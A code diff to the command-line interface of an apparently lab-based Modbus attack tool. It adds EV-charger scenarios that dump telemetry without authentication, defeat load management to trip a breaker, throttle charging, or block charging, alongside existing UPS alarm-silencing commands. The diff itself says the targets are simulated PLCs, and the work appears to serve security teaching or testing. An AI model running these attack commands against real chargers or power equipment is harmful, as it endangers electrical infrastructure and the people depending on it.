@@ -51,6 +51,14 @@ UPS (defaults to the UPS port):
     python -m pwn_modbus.attacker ups-silence      # mute the alarm (stealth)
     python -m pwn_modbus.attacker ups-restore      # reset to safe defaults
 
+EV charger (defaults to the EV-charger port):
+
+    python -m pwn_modbus.attacker evse-dump        # read the charger (no auth)
+    python -m pwn_modbus.attacker evse-overload    # defeat load management -> trip the breaker
+    python -m pwn_modbus.attacker evse-throttle    # pin the limit to 6 A -> car charges at a trickle
+    python -m pwn_modbus.attacker evse-stop        # clear the enable -> car never charges
+    python -m pwn_modbus.attacker evse-restore     # reset to safe defaults
+
 All scenarios target the local, simulated PLCs in this lab. Using them against any
 system you do not own and have permission to test is illegal.
 """
@@ -62,6 +70,7 @@ import asyncio
 
 from .. import config
 from . import (
+    evcharger_exploits,
     exploits,
     hp_exploits,
     meter_exploits,
@@ -107,6 +116,13 @@ _UPS_SCENARIOS = {
     "ups-drain",
     "ups-silence",
     "ups-restore",
+}
+_EVSE_SCENARIOS = {
+    "evse-dump",
+    "evse-overload",
+    "evse-throttle",
+    "evse-stop",
+    "evse-restore",
 }
 
 
@@ -193,6 +209,15 @@ def main() -> None:
     )
     sub.add_parser("ups-silence", help="mute the audible alarm")
     sub.add_parser("ups-restore", help="reset the UPS to safe defaults")
+    # EV charger.
+    sub.add_parser("evse-dump", help="read all EV-charger telemetry and controls")
+    sub.add_parser("evse-overload", help="defeat load management and overload the supply")
+    p_ev_th = sub.add_parser("evse-throttle", help="pin the current limit to a trickle")
+    p_ev_th.add_argument(
+        "--amps", type=float, default=6.0, help="forced current limit A (default: %(default)s)"
+    )
+    sub.add_parser("evse-stop", help="clear the charge enable so the car never charges")
+    sub.add_parser("evse-restore", help="reset the EV charger to safe defaults")
 
     args = parser.parse_args()
 
@@ -206,6 +231,8 @@ def main() -> None:
         defaults = (config.VFD_HOST, config.VFD_PORT, config.VFD_UNIT_ID)
     elif args.scenario in _UPS_SCENARIOS:
         defaults = (config.UPS_HOST, config.UPS_PORT, config.UPS_UNIT_ID)
+    elif args.scenario in _EVSE_SCENARIOS:
+        defaults = (config.EVCHARGER_HOST, config.EVCHARGER_PORT, config.EVCHARGER_UNIT_ID)
     else:
         defaults = (config.PLC_HOST, config.PLC_PORT, config.PLC_UNIT_ID)
     host = args.host if args.host is not None else defaults[0]
@@ -249,6 +276,11 @@ def main() -> None:
         "ups-drain": lambda: ups_exploits.drain(host, port, unit),
         "ups-silence": lambda: ups_exploits.silence(host, port, unit),
         "ups-restore": lambda: ups_exploits.restore(host, port, unit),
+        "evse-dump": lambda: evcharger_exploits.dump(host, port, unit),
+        "evse-overload": lambda: evcharger_exploits.overload(host, port, unit),
+        "evse-throttle": lambda: evcharger_exploits.throttle(host, port, unit, args.amps),
+        "evse-stop": lambda: evcharger_exploits.stop(host, port, unit),
+        "evse-restore": lambda: evcharger_exploits.restore(host, port, unit),
     }[args.scenario]
     asyncio.run(coro())
 
